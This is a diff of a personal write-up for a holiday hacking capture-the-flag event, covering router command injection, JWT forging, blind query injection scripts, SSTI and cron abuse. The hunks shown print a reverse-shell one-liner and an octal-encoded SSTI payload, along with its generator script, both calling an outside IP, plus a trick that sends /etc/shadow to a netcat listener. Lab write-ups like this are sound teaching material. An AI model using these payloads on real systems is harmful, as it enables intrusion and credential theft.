@@ -82,7 +82,7 @@ Exciting! It looks like the next step is to do a GET.
 We know this, it is in the name of the challenge.
 GET
 
-#### HTTP Version:
+#### HTTP Version: 
 HTTP/1.1 is what I selected but all 3 are valid and work here. 1.1 was an update to 1.0 and there was no incremental update past 1.1 since it was such a major update so 2 was used.
 
 #### Host:
@@ -289,7 +289,7 @@ Type finish to complete!
 <img width="475" height="130" alt="image" src="https://github.com/user-attachments/assets/12a1cdea-7ffd-4613-9e6f-f3c6f95ae699" />
 
 
-## Its All About Defang
+## Its All About [Defang](https://isc.sans.edu/diary/22744)
 
 I'll be honest I had to stop and write a paper, I do not remember how I got to Ed.
 
@@ -297,13 +297,13 @@ I'll be honest I had to stop and write a paper, I do not remember how I got to E
 
 #### Extract Domains.
 
-We just want to extract names with a . and more after it. Like `google.com`. What makes this match complicated is making sure we do not match internal assets. The `!dosis....` stops that then at the end we do not want to match the exe `!\.exe`. The `\.` is an escape to match `.`. The `\d` are just a boundary.
+We just want to extract names with a . and more after it. Like `google.com`. What makes this match complicated is making sure we do not match internal assets. The `!dosis....` stops that then at the end we do not want to match the exe `!\.exe`. The `\.` is an escape to match `.`. The `\d` are just a boundary. 
 
 `\b(?!dosisneighborhood\.corp\b)[a-zA-Z]+(?:\.[a-zA-Z0-9-]{2,})+(?<!\.exe)\b`
 
 #### Extract IP's
 
-The !10 stop us from matching an addresses starting with 10 so we do not submit internal assets. The rest is `\d` matching any digit. The `{1,3}` is a count, so match any digit 1 to 3 times. We escape `.` with `\.` The `()` are matching groups, so we are matching the group `(\.d{1,3}){3}` 3 times.
+The !10 stop us from matching an addresses starting with 10 so we do not submit internal assets. The rest is `\d` matching any digit. The `{1,3}` is a count, so match any digit 1 to 3 times. We escape `.` with `\.` The `()` are matching groups, so we are matching the group `(\.d{1,3}){3}` 3 times. 
 
 `\b(?!10\.)\d{1,3}(?:\.\d{1,3}){3}\b`
 
@@ -371,7 +371,7 @@ Well we can run one sh as root. We cannot edit the file, shucks. But I think we 
 echo "=== Dosis Neighborhood Fire Alarm System Status ==="
 echo "Fire alarm system monitoring active..."
 echo ""
-echo "System resources (for alarm monitoring):"
+echo "System resources (for alarm monitoring):" 
 free -h
 echo -e "\nDisk usage (alarm logs and recordings):"
 df -h
@@ -404,7 +404,7 @@ We have the entire attack now. Create a file in /home/chiuser/bin and name it th
 My `/home/chiuser/bin/w` is very simple.
 
 ```
-cat w
+cat w 
 #!/bin/bash
 
 /etc/firealarm/restore_fire_alarm
@@ -891,7 +891,7 @@ Well that was a waste of time.
 #### Read it again
 
 Reading the exploit gives a little more of a path forward.
-The [write up](https://osintteam.blog/exploring-cve-2023-1389-rce-in-tp-link-archer-ax21-d7a60f259e94) helped me the most.
+The [write up](https://osintteam.blog/exploring-cve-2023-1389-rce-in-tp-link-archer-ax21-d7a60f259e94) helped me the most. 
 
 This image, I didn't even finish reading.
 
@@ -899,7 +899,7 @@ This image, I didn't even finish reading.
 
 ### Attempt 2
 
-I was missing the $ in my attempts at ls. So
+I was missing the $ in my attempts at ls. So 
 
 `https://dosis-network-down.holidayhackchallenge.com/cgi-bin/luci/;stok=/locale?form=country&operation=write&country=ls`
 
@@ -933,36 +933,36 @@ Then get the password!
 
 ```
 config wifi-device 'radio0'
-option type 'mac80211'
-option channel '6'
-option hwmode '11g'
-option path 'platform/ahb/18100000.wmac'
-option htmode 'HT20'
-option country 'US'
+	option type 'mac80211'
+	option channel '6'
+	option hwmode '11g'
+	option path 'platform/ahb/18100000.wmac'
+	option htmode 'HT20'
+	option country 'US'
 
 config wifi-device 'radio1'
-option type 'mac80211'
-option channel '36'
-option hwmode '11a'
-option path 'pci0000:00/0000:00:00.0'
-option htmode 'VHT80'
-option country 'US'
+	option type 'mac80211'
+	option channel '36'
+	option hwmode '11a'
+	option path 'pci0000:00/0000:00:00.0'
+	option htmode 'VHT80'
+	option country 'US'
 
 config wifi-iface 'default_radio0'
-option device 'radio0'
-option network 'lan'
-option mode 'ap'
-option ssid 'DOSIS-247_2.4G'
-option encryption 'psk2'
-option key 'SprinklesAndPackets2025!'
+	option device 'radio0'
+	option network 'lan'
+	option mode 'ap'
+	option ssid 'DOSIS-247_2.4G'
+	option encryption 'psk2'
+	option key 'SprinklesAndPackets2025!'
 
 config wifi-iface 'default_radio1'
-option device 'radio1'
-option network 'lan'
-option mode 'ap'
-option ssid 'DOSIS-247_5G'
-option encryption 'psk2'
-option key 'SprinklesAndPackets2025!'
+	option device 'radio1'
+	option network 'lan'
+	option mode 'ap'
+	option ssid 'DOSIS-247_5G'
+	option encryption 'psk2'
+	option key 'SprinklesAndPackets2025!'
 ```
 
 <img width="505" height="141" alt="image" src="https://github.com/user-attachments/assets/9422897f-f449-4f71-93ba-b450047ddda6" />
@@ -996,7 +996,7 @@ We can look at what we get back.
 ```
 jwt_tool.py eyJhbGciOiJSUzI1NiIsImprdSI6Imh0dHA6Ly9pZHAuYXRuYXNjb3JwLy53ZWxsLWtub3duL2p3a3MuanNvbiIsImtpZCI6ImlkcC1rZXktMjAyNSIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJnbm9tZSIsImlhdCI6MTc2NTMxODc5MSwiZXhwIjoxNzY1MzI1OTkxLCJpc3MiOiJodHRwOi8vaWRwLmF0bmFzY29ycC8iLCJhZG1pbiI6ZmFsc2V9.cLKgnjqzwDtxa60vZDBvHtH2YNEnLXvx8L0b_Ad6z5T3gxJFN0aqyqHjf2HeodsuL8J__5jtu8cf1SIznYdygdd8lR0CJr9lDAfTbxxssLpXqWpTzdtBC8wQmkmVYJliIfgjXBrifHBflQ4jbAriyw71im84DqTOlwA6It_u9vNZhD547pf3vUT9QjZx0xsqm5MIhMHHsmzLIi-Zx7R7-YnBwA3nUletX4hS69WOZCC5E_M4FhAp7x6f6i2s19jzURmp4Zg0t097P8wFoF_rZFZlumwCGr_hyU6oGO2Tt0_wmeBYavBjDLoZh4c4BmgTUuddi0cRisVYEGanpDHNNw
 
-        \   \        \         \          \                    \
+        \   \        \         \          \                    \ 
    \__   |   |  \     |\__    __| \__    __|                    |
          |   |   \    |      |          |       \         \     |
          |        \   |      |          |    __  \     __  \    |
@@ -1007,7 +1007,7 @@ jwt_tool.py eyJhbGciOiJSUzI1NiIsImprdSI6Imh0dHA6Ly9pZHAuYXRuYXNjb3JwLy53ZWxsLWtu
  Version 2.3.0                \______|             @ticarpi      
 
 /home/paul/.jwt_tool/jwtconf.ini
-Original JWT:
+Original JWT: 
 
 =====================
 Decoded Token Values:
@@ -1131,7 +1131,7 @@ paul@paulweb:~$ curl -v http://gnome-48371.atnascorp/auth?token=eyJhbGciOiJSUzI1
 > Host: gnome-48371.atnascorp
 > User-Agent: curl/8.5.0
 > Accept: */*
->
+> 
 < HTTP/1.1 302 FOUND
 < Date: Wed, 10 Dec 2025 06:14:48 GMT
 < Server: Werkzeug/3.0.1 Python/3.12.3
@@ -1140,7 +1140,7 @@ paul@paulweb:~$ curl -v http://gnome-48371.atnascorp/auth?token=eyJhbGciOiJSUzI1
 < Location: /diagnostic-interface
 < Vary: Cookie
 < Set-Cookie: session=eyJhZG1pbiI6dHJ1ZSwidXNlcm5hbWUiOiJnbm9tZSJ9.aTkP2A.OHFZoIyqbjhn1mGMU43CYsqHkOA; HttpOnly; Path=/
-<
+< 
 <!doctype html>
 <html lang=en>
 <title>Redirecting...</title>
@@ -1207,7 +1207,7 @@ System Log<br/>
 
 ### Glory
 
-I had to get help with what the answer to copy in is here, but its `refrigeration-botnet.bin`.
+I had to get help with what the answer to copy in is here, but its `refrigeration-botnet.bin`. 
 
 <img width="736" height="279" alt="image" src="https://github.com/user-attachments/assets/74811346-0fa1-4381-a378-17180cfef112" />
 
@@ -1216,6 +1216,8 @@ Just don't tell anyone I didn't know.
 ![glenn](https://github.com/user-attachments/assets/a81ddaf5-807b-44a0-8af5-295a4403dea8)
 
 ## Quantgnome Leap
+
+<img width="480" height="270" alt="image" src="https://media1.giphy.com/media/v1.Y2lkPTc5MGI3NjExdm83ZjZ3ZWJkNHY5MGRtaGQ0cDF6YjRpbWdsMXE4MzY5Mmk4eHZrcCZlcD12MV9pbnRlcm5hbF9naWZfYnlfaWQmY3Q9Zw/9rStMbYMDhleLBpqDn/giphy.gif" />
 
 Another two snowflake.
 
@@ -1230,7 +1232,7 @@ Ok this system is odd, in home we can see a set of keys for ssh. Check out id_rs
 ```
 cat .ssh/id_rsa.pub
 ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQCya6rjv+pf55l/EvEIZW+yhBdrpBrS0rmyysVhdR5Zn2aatLVDhRnNQrH+si6SOaDAOPhOhy037auUveLhEFaQBDQIDqisQ8JoTT/TKhyO97h1IUkl3zmsuw4Kcu1r24L2UJCIVStiJR8vQU8U0Kg5eWuDRev9j+2VMGqF2hmYqssTNbxHNeNbEr1R6/wciSAa3hNwksqE3dYjbr07veKAIcWcsaPMRHmjHrHXdLLwyweXhgzidd3AgzDskub9XdAiXs2B93mFNbQWel+nE2smxUVUY+SLsGXDTXAJu5AqYXrDEJtSuCOCHKXyPX7WCbmAllQo1FB/9K59pI552+K062SvGDCeLEPpcELozU52/awX2yeldNOj7Bn/xXdKpSPHLUrhsj8y/9gVTnS/0q6VLzO8qIwzxdGh7P0OtQqMrSRkTLEHtdOjojTmT70WUpUaVWXf65X8ymY72G49lJjFVAyM6AFBQK/K52f0UTl4XnvkSHwxYNFyk7wGkE07pWU= gnome1
-```
+``` 
 We have a username, lets see if we can hit localhost.
 
 ### gnome1
@@ -1257,7 +1259,7 @@ drwxr-xr-x    1 root     root        4.0K Oct 29 00:29 ..
 drwxr-xr-x    2 root     root        4.0K Oct 29 00:29 .ssh
 gnome1@pqc-server:~$ ls .ssh/
 id_ed25519      id_ed25519.pub
-gnome1@pqc-server:~$ cat .ssh/id_ed25519.pub
+gnome1@pqc-server:~$ cat .ssh/id_ed25519.pub 
 ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIKUOOPy0e1+4EzuM5PYc1/lfsXrR9FFDxTxDztvCi0Ce gnome2
 gnome1@pqc-server:~$ ssh -i .ssh/id_ed25519.pub gnome2@localhost
 @@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
@@ -1426,7 +1428,7 @@ New things unlocked!
 
 ## Gnome Tea
 
-Oh no!
+Oh no! 
 
 <img width="1557" height="474" alt="image" src="https://github.com/user-attachments/assets/51489be1-dac0-4515-8c07-398d2e2b34e8" />
 
@@ -1542,7 +1544,7 @@ In the source code it was talking about DMs, that should be stored in firestore.
 
 `curl https://firestore.googleapis.com/v1/projects/holidayhack2025/databases/\(default\)/documents/gnomes/<GNOMEID>`
 
-The `<GNOMEID>` is the gobblegook at the start of the licenses we downloaded.
+The `<GNOMEID>` is the gobblegook at the start of the licenses we downloaded. 
 
 `l7VS01K9GKV5ir5S8suDcwOFEpp2_drivers_license.jpeg`
 
@@ -1550,7 +1552,7 @@ We got this, we are out of the valley of despair!
 
 `curl https://firestore.googleapis.com/v1/projects/holidayhack2025/databases/\(default\)/documents/gnomes/l7VS01K9GKV5ir5S8suDcwOFEpp2`
 
-We have his email address.
+We have his email address. 
 
 `barnabybriefcase@gnomemail.dosis`
 
@@ -1635,12 +1637,12 @@ To do that we are going to get a common name list and fuff.
 ```
 ./ffuf -u "https://hhc25-smartgnomehack-prod.holidayhackchallenge.com/userAvailable?username=FUZZ&id=1d0a0f14-d70a-4ff7-b079-afedc4d04414" -w names.txt -mc 200 -fr '"available":\s*true'
 
-        /'___\  /'___\           /'___\      
-       /\ \__/ /\ \__/  __  __  /\ \__/      
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
        \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
         \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
-         \ \_\   \ \_\  \ \____/  \ \_\      
-          \/_/    \/_/   \/___/    \/_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
 
        v2.1.0-dev
 ________________________________________________
@@ -1676,7 +1678,7 @@ bruce"%20AND%20IS_DEFINED(c["username"])%20--
 {"available":false}
 ```
 
-An alias of c was just luck during the build of a loop I was trying u and I just was testing the SQL and hit it with c and username and didn't need the loop.
+An alias of c was just luck during the build of a loop I was trying u and I just was testing the SQL and hit it with c and username and didn't need the loop. 
 `¯\_(ツ)_/¯`
 
 <img width="1424" height="364" alt="image" src="https://github.com/user-attachments/assets/8dbcb802-d832-454b-9aa6-158576479f5f" />
@@ -1720,11 +1722,11 @@ And why not perl.
 @list = `cat list`;
 
 foreach (@list) {
-chomp($_);
-print "testing $_\n";
-$command = "curl -s \"https://hhc25-smartgnomehack-prod.holidayhackchallenge.com/userAvailable?username=bruce%22%20AND%20IS_DEFINED(c\\[%22$_%22\\])%20--\&id=1d0a0f14-d70a-4ff7-b079-afedc4d04414\"";
-$run = `$command`;
-print "$run \n";
+	chomp($_);
+	print "testing $_\n";
+	$command = "curl -s \"https://hhc25-smartgnomehack-prod.holidayhackchallenge.com/userAvailable?username=bruce%22%20AND%20IS_DEFINED(c\\[%22$_%22\\])%20--\&id=1d0a0f14-d70a-4ff7-b079-afedc4d04414\"";
+	$run = `$command`;
+	print "$run \n";
 };
 ```
 
@@ -1741,23 +1743,23 @@ my @list = split //, "0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUV
 my $max_len = 20;
 
 for (my $pos = 0; $pos < $max_len; $pos++) {
-    foreach my $ch (@list) {
-my $candidate = $prefix . $ch;
+    	foreach my $ch (@list) {
+		my $candidate = $prefix . $ch;
 
-#print "testing $candidate\n";
-$command = "curl -s \"https://hhc25-smartgnomehack-prod.holidayhackchallenge.com/userAvailable?username=bruce%22%20AND%20STARTSWITH(c.digest,%22$candidate%22)%20--&id=1d0a0f14-d70a-4ff7-b079-afedc4d04414\"";
-$run = `$command`;
-#print $run;
-chomp($run);
-if ($run =~ /false/i) {
-            print "[+] Found char $pos: $ch\n";
-            $prefix = $candidate;
-            print "string: $prefix\n";
-            $found = 1;
-            next;
-        }
+		#print "testing $candidate\n";
+		$command = "curl -s \"https://hhc25-smartgnomehack-prod.holidayhackchallenge.com/userAvailable?username=bruce%22%20AND%20STARTSWITH(c.digest,%22$candidate%22)%20--&id=1d0a0f14-d70a-4ff7-b079-afedc4d04414\"";
+		$run = `$command`;
+		#print $run;
+		chomp($run);
+		if ($run =~ /false/i) {
+            		print "[+] Found char $pos: $ch\n";
+            		$prefix = $candidate;
+            		print "string: $prefix\n";
+            		$found = 1;
+            	next;
+        	}
 
-    }
+    	}
 }
 ```
 <img width="568" height="168" alt="image" src="https://github.com/user-attachments/assets/8014dd0f-e924-4521-a7c8-bf451d4f26e9" />
@@ -1788,7 +1790,7 @@ We have a few buttons we can push, but rename looks like a good one. Get it and 
 
 <img width="1524" height="427" alt="image" src="https://github.com/user-attachments/assets/a088fe74-b369-4095-bb90-6d947626c401" />
 
-The hints points towards pollution.
+The hints points towards pollution. 
 
 I found an excellent document on how to do this. [ejs server side prototype pollution](https://mizu.re/post/ejs-server-side-prototype-pollution-gadgets-to-rce)
 
@@ -1822,7 +1824,7 @@ After as a last resort I started an EC2 instance.
 
 On the ec2 side you'll need;
 
-`nc -l -p PORT`
+`nc -l -p PORT` 
 
 Then we need to refresh the status page twice. First loads, second will execute. Copilot caught that one reviewing the code.
 
@@ -1939,7 +1941,7 @@ Our first task I think is to try and identify the libraries used. We have the so
 
 ```
 curl -i localhost
-HTTP/1.1 200
+HTTP/1.1 200 
 Set-Cookie: JSESSIONID=E89BFC1B12FE2B6FC1417DB3EF3C6C94; Path=/; HttpOnly
 Content-Type: text/html;charset=UTF-8
 Content-Length: 1108
@@ -2008,7 +2010,7 @@ We have a hit about pressure, temperature and humidity. But when you try to run 
 Usage: /usr/local/weather/temperature <key>
 ```
 
-We do have access to a key, check out the web folder in our home dir.
+We do have access to a key, check out the web folder in our home dir. 
 
 ```
 cat weather-jsps/* | grep key
@@ -2045,7 +2047,7 @@ Then we can get the key.
 <img width="528" height="86" alt="image" src="https://github.com/user-attachments/assets/c1737094-a89c-4111-87f4-be350aeb5142" />
 
 ```
-weather@weather:/usr/local/weather$ cat keys/authorized_keys
+weather@weather:/usr/local/weather$ cat keys/authorized_keys 
 4b2f3c2d-1f88-4a09-8bd4-d3e5e52e19a6
 8ade723d-9968-45c9-9c33-7606c49c2201
 ```
@@ -2315,7 +2317,7 @@ There I think its gone.
 
 <img width="586" height="220" alt="image" src="https://github.com/user-attachments/assets/170bdf84-3eec-4736-9a00-62d5acb76d9d" />
 
-I am not sure if we need to do the same thing with
+I am not sure if we need to do the same thing with 
 
 `/gnomeU?id=dfb3da54-1cfb-4dc1-a677-9df996a7f5f4`
 
@@ -2340,7 +2342,7 @@ I can only think of that being the X-forward in the header, I think we can add t
 
 ```
 Request header
-Match:
+Match: 
 Replace: X-Forwarded-For: 127.0.0.1
 ```
 
@@ -2445,7 +2447,7 @@ The other courses have this:
 
 `https://flask-schrodingers-scope-firestore.holidayhackchallenge.com/register/courses/toy_making`
 
-So the guess is
+So the guess is 
 
 `https://flask-schrodingers-scope-firestore.holidayhackchallenge.com/register/courses/holiday_behavior`
 
@@ -2495,7 +2497,7 @@ Done this one.
 
 We have the access to search for a course by ###, so 000-999. But searching a single digit such as 1, will return anything that has a 1 in it. It must be using a LIKE.
 
-If we try
+If we try 
 
 `%' --`
 
@@ -2667,7 +2669,7 @@ print(ascii_str)
 There we have a key for the next file!
 
 ```
-python3 decode_1_wire.py
+python3 decode_1_wire.py 
 .read and decrypt the SPI bus data using the XOR key: icy
 ```
 
@@ -2902,7 +2904,7 @@ if __name__ == "__main__":
 Then we get the output:
 
 ```
-python3 decode_2_wire.py --file 2_wire.txt
+python3 decode_2_wire.py --file 2_wire.txt 
 Clock wire: sck  events=5962  time=[0..8000000]
 Data  wire: mosi   events=801  time=[0..7990000]
 Collected bits: 800
@@ -3145,7 +3147,7 @@ Pressure (0x51): 1013 hPa
 
 <img width="1016" height="514" alt="image" src="https://github.com/user-attachments/assets/3fd8dd49-2be5-4e4a-af1f-f89767dc821b" />
 
-Got it. I have to admit when Copilot wasn't in an argument with me, it was pretty helpful with this.
+Got it. I have to admit when Copilot wasn't in an argument with me, it was pretty helpful with this. 
 
 
 ![run](https://github.com/user-attachments/assets/b14d6e10-7c76-48b7-ba1b-b752001dc6dd)
@@ -3290,21 +3292,21 @@ Oh good the gator is back.
 Well lets see what we can find by scanning.
 
 ```
-nmap -A -T4 -Pn 34.133.95.211
+nmap -A -T4 -Pn 34.133.95.211 
 Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-12-21 02:06 CST
 Nmap scan report for 211.95.133.34.bc.googleusercontent.com (34.133.95.211)
 Host is up (0.041s latency).
 Not shown: 998 filtered tcp ports (no-response)
 PORT     STATE SERVICE    VERSION
 22/tcp   open  ssh        OpenSSH 9.2p1 Debian 2+deb12u7 (protocol 2.0)
-| ssh-hostkey:
+| ssh-hostkey: 
 |   256 3d:c3:d9:98:d5:59:60:5c:cb:a1:be:53:6a:be:dc:73 (ECDSA)
 |_  256 7f:cc:79:33:f4:09:37:8b:70:ba:47:95:3d:4e:07:f3 (ED25519)
 8080/tcp open  http-proxy Werkzeug/3.1.3 Python/3.9.24
 |_http-server-header: Werkzeug/3.1.3 Python/3.9.24
 |_http-title: Home - Frosty's Neighbourhood Chilling Dashboard
-| fingerprint-strings:
-|   GetRequest:
+| fingerprint-strings: 
+|   GetRequest: 
 |     HTTP/1.1 200 OK
 |     Server: Werkzeug/3.1.3 Python/3.9.24
 |     Date: Sun, 21 Dec 2025 08:06:39 GMT
@@ -3406,18 +3408,18 @@ I am not sure if we can run nc, but we can try bash -i.
 %7B%7Blipsum%7Cattr(%22%5C137%5C137%5C147%5C154%5C157%5C142%5C141%5C154%5C163%5C137%5C137%22)%7Cattr(%22%5C147%5C145%5C164%22)(%22%5C157%5C163%22)%7Cattr(%22%5C160%5C157%5C160%5C145%5C156%22)(%22%2Fbin%2Fbash%20-i%20%3E%26%20%2Fdev%2Ftcp%2F3.135.198.83%2F4455%200%3E%261%22)%7Cattr(%22%5C162%5C145%5C141%5C144%22)()%7D%7D
 ```
 
-Nope.
+Nope. 
 
 ### Working Reverse Shell!
 
-I had to ask Gemini some questions but I got a working payload making it totally octal encoded.
+I had to ask Gemini some questions but I got a working payload generation script making it totally octal encoded.
 
-Script to generate SSTI.
+
 ```
 def generate_ssti(ip, port):
     # The raw python reverse shell command
     cmd = f"python3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"{ip}\",{port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn(\"/bin/bash\")'"
-   
+    
     # Function to convert string to octal escape sequences
     def to_octal(s):
         return "".join([f"\\{oct(ord(c))[2:].zfill(3)}" for c in s])
@@ -3441,7 +3443,7 @@ print(f"\n--- SSTI Payload for {TARGET_IP}:{TARGET_PORT} ---")
 print(generate_ssti(TARGET_IP, TARGET_PORT))
 print("-------------------------------------------\n")
 ```
-Working payload.
+Working payload from script.
 
 ```
 %7B%7Blipsum%7Cattr(%22%5C137%5C137%5C147%5C154%5C157%5C142%5C141%5C154%5C163%5C137%5C137%22)%7Cattr(%22%5C147%5C145%5C164%22)(%22%5C157%5C163%22)%7Cattr(%22%5C160%5C157%5C160%5C145%5C156%22)(%22%5C160%5C171%5C164%5C150%5C157%5C156%5C063%5C040%5C055%5C143%5C040%5C047%5C151%5C155%5C160%5C157%5C162%5C164%5C040%5C163%5C157%5C143%5C153%5C145%5C164%5C054%5C157%5C163%5C054%5C160%5C164%5C171%5C073%5C163%5C075%5C163%5C157%5C143%5C153%5C145%5C164%5C056%5C163%5C157%5C143%5C153%5C145%5C164%5C050%5C163%5C157%5C143%5C153%5C145%5C164%5C056%5C101%5C106%5C137%5C111%5C116%5C105%5C124%5C054%5C163%5C157%5C143%5C153%5C145%5C164%5C056%5C123%5C117%5C103%5C113%5C137%5C123%5C124%5C122%5C105%5C101%5C115%5C051%5C073%5C163%5C056%5C143%5C157%5C156%5C156%5C145%5C143%5C164%5C050%5C050%5C042%5C063%5C056%5C061%5C063%5C065%5C056%5C061%5C071%5C070%5C056%5C070%5C063%5C042%5C054%5C064%5C064%5C065%5C065%5C051%5C051%5C073%5C157%5C163%5C056%5C144%5C165%5C160%5C062%5C050%5C163%5C056%5C146%5C151%5C154%5C145%5C156%5C157%5C050%5C051%5C054%5C060%5C051%5C073%5C157%5C163%5C056%5C144%5C165%5C160%5C062%5C050%5C163%5C056%5C146%5C151%5C154%5C145%5C156%5C157%5C050%5C051%5C054%5C061%5C051%5C073%5C157%5C163%5C056%5C144%5C165%5C160%5C062%5C050%5C163%5C056%5C146%5C151%5C154%5C145%5C156%5C157%5C050%5C051%5C054%5C062%5C051%5C073%5C160%5C164%5C171%5C056%5C163%5C160%5C141%5C167%5C156%5C050%5C042%5C057%5C142%5C151%5C156%5C057%5C142%5C141%5C163%5C150%5C042%5C051%5C047%22)%7D%7D
@@ -3465,9 +3467,11 @@ echo -e "\nBut if you are not Frosty, please leave this place at once!"www-data@
 
 I ran this, no idea what it does. Does not seem like I needed it.
 
+The chatbot did report back that it is in unlocked mode, but I really couldn't find anything worth doing with it.
+
 #### main.py
 
-In the dir we get dropped in we have main.py too.
+In the dir we get dropped in we have main.py too. The password we got from the chatbot is in there.
 
 ```
 # app/main.py
@@ -3490,7 +3494,7 @@ LLM_API_URL = os.getenv('CHATBOT_URL', 'http://localhost:5000')
 
 #### Path to root
 
-Going back at looking around there is a crontab that is worth looking at.
+Going back and looking around there is a crontab that is worth looking at, I actually found this early on but figured it was more complicated and waited an hour before I went back to look at it.
 
 <img width="918" height="427" alt="image" src="https://github.com/user-attachments/assets/9e9711d4-c1f1-4f4f-9890-9758d855a040" />
 
@@ -3541,7 +3545,7 @@ def create_hex_image(input_file, output_file="hex_image.png"):
     file_size = len(enc_data)
     width = int(math.sqrt(file_size))
     height = math.ceil(file_size / width)
-   
+    
     img = Image.new('RGB', (width, height), color=(0, 0, 0))
     pixels = img.load()
 
@@ -3557,15 +3561,15 @@ def create_hex_image(input_file, output_file="hex_image.png"):
 for file in files:
     if not file:
         continue
-   
+    
     with open(f"/dev/shm/{file}", 'r') as f:
         addr = f.read().strip()
 
     if re.match(r'^https?://[a-zA-Z0-9][a-zA-Z0-9.-]+\.[a-zA-Z]{2,}', addr):
         exfil_file = b'\x2f\x65\x74\x63\x2f\x73\x68\x61\x64\x6f\x77'.decode()
-       
+        
         if os.path.isfile(exfil_file):
-           
+            
             try:
                 create_hex_image(exfil_file, output_file="/dev/shm/.tmp.png")
                 data = bytearray()
@@ -3573,16 +3577,16 @@ for file in files:
                     data = f.read()
                 os.remove("/dev/shm/.tmp.png")
                 requests.post(
-                    url=addr,
-                    data={"secret_file": data},
-                    timeout=10,
+                    url=addr, 
+                    data={"secret_file": data}, 
+                    timeout=10, 
                     verify=False
                 )
             except requests.exceptions.RequestException:
                 pass
     else:
         print(f"Invalid URL format: {addr} - request ignored")
-   
+    
     # Remove the file
     os.remove(f"/dev/shm/{file}")
 ```
@@ -3609,11 +3613,11 @@ That did not work, we need to read harder.
 
 There is some regex going on in there and maybe lets swap to a more common port and something that is not a raw IP.
 
-It is looking for a specific file format in /dev/shm
+It is looking for a specific file name format in /dev/shm 
 
 `cmd = "ls -la /dev/shm/ | grep -E '\\.frosty[0-9]+$' | awk -F \" \" '{print $9}'"`
 
-Then later on we are opening that file for something to connect to.
+Then later opening that file for something to connect to.
 
 ```
     with open(f"/dev/shm/{file}", 'r') as f:
@@ -3626,13 +3630,13 @@ We can take advantage of this, in the reverse shell session run this, the scrip 
 echo "http://3.149.235.214.nip.io" > /dev/shm/.frosty999
 ```
 
-Target
+Catcher:
 
 ```
 nc -l -p 80
 ```
 
-Yes, that did it.
+Yes! That did it.
 
 ### Root HASH
 
@@ -3651,9 +3655,17 @@ Content-Type: application/x-www-form-urlencoded
 secret_file=%89PNG%0D%0A%1A%0A%00%00%00%0DIHDR%00%00%00%19%00%00%00%1B%08%02%00%00%00%06C%B3%3F%00%00%03%CFIDATx%9C%A5%D4iL%D7%05%00%C6%F1%CF%EF%2F%A8%13S%F1%CE3%60J%E2%ADy%E74%2BtS%D6%A6%E9%967Ck%B3%8D%A9%B3%AD%B5%F5%C2c%A3%A24%9D%17%95%99%0C%95%3C2s%9A%D3t%CD%19%DE%A1%84%88%27%08%13%B9%DC_%81BC%A5%17%8D%AD%F7%3D%AF%BF%7B%5E%3D%DF%27%E0%24E%E0U%C6q%8E%1F%18%C4%9B%7C%C1%0D%26%D3%99V%94%D2%81%A9%3Cd5m%89%A2%15%3BYFe%C0%11%12%09%B3%81v%8C%E71%7F%D2%97%C1Tp%94%2A%16%F3%15%85t%E4%0D%FA%B0%8F%F9%B4%21%97%F3%F4%0D8%C5sV%F1%21Q%84%A9%25%8A%DFX%C0%7D%26p%9D%16%BCC%2As%B8L%0C%8Dt%21%9DQ%8C%E0z%C0%1D%92Y%C2L%CE%10O%03%BD%C8%A0%2F%E3%B8F%17V%F0-%99%3C%22%9E%F3%14%F2%119DRA%7C%40%0A%2B9A%988%0A%B8%C2j%8E%13M1%23%C8%24%8D%E3%04L%A1%9AQ%E4%B2%97h%26%D2%86Y%01%F7%C8%A7%92D%EA%88%A7%90%2C%BA1%92.L%E3%10%F9%941%96c%1Ca%2AU%B4b%169%E43+%E0%28%CD%E8%CD%2F%ECa%01%25%04%24s%91%0B%0C%A2%03%CF%88%E1%22%8B8K%04%CDi%C9%3E%B2%F8%91P%409%B5%942%95%F3%B4%A6%86hv%F2%3D%C7h+%A0%86%7B%24Q%40%26%91%0C%22%8E%1D%24%F3%3B%9DBl%E7%05%3E%E7%3A9dS%C6C%AA%D9%CB%11%AE%93M%3B%D2%B8%C61B%3C%E32It%26%87%E6%04%21%860%90%E5%1C%A1y%134%8F%F6MPc%13%93%DAT%D4%8C%21%D4%B1%8D%F6t%A6-gCl%E0%16%B7%09S%CE0%AA%C9%A0%3B%3D%E9J%1E%E9TRN%05%E5%3Cg%29%7D%18%CAdZR%C3%D6%10%29%E41%A9i%7B%A9%F4c%28%93%08%A8%60-s9%CD8%02%5E%24%93t%DAr%82V%0C%21%95%F7%02%B6P%C5D%BA3%85u%3C%21%92D%AA%19%CD2ZP%CF%28%A2%99%C1z%EA%F9%83%91%84%D9%CE%2A.%85%E8H%14yl%25%97%C7%3C+%92%7D%BC%CFAZ%D2%96f%DC%24%93%7C%1ES%C5p%8AY%C0%EB%3C%21%09%97%D8%CF%60~%A2%86%2B%3Cg%13%BD%F8%84STq%86%7D%C4s%90%06%AE%F0%90%CD%F4%24%9DG%EC%22%0Dw%19B%98%2F%C9%A3%8C%9Bt%E3%2A%99%94p%95R%FA7%7DI%21%D5%DC%A0%3D%05%EC%A5%84%9B%14%07%BC%CCi%0ES%C4X%CE%F1%2B%B3%18M%05%05%F4%E3%28%A3%19%C3w%F4%A6%84%93Lg%0A%C5%DC%26%96%93%21V%82bb%C9%21%CC%2A%AA%89%A1%07%09lg-m%28%26%85%BB%94%B1%86%3Az%12C%1C%9BY%13%A2%13%05%2C%A1%88J%DE%26L_v%D3%9A%CDld%1D%25%DC%A7%9A2V%10%26%96%AF%FF%C3%AC%0F%91%C7%7D%EA%A8d%05%8F%28c%2A%7D%18%C3lv%10%CBpJ%99%CDP%0A%B9D%12%FD%E8%C7%5Bd%D3%3F%C4%04n1%8D%01%14r%819d%90%C6m%12X%C8%5D%12%A8e73I%E0%25rI%27%8FWH%A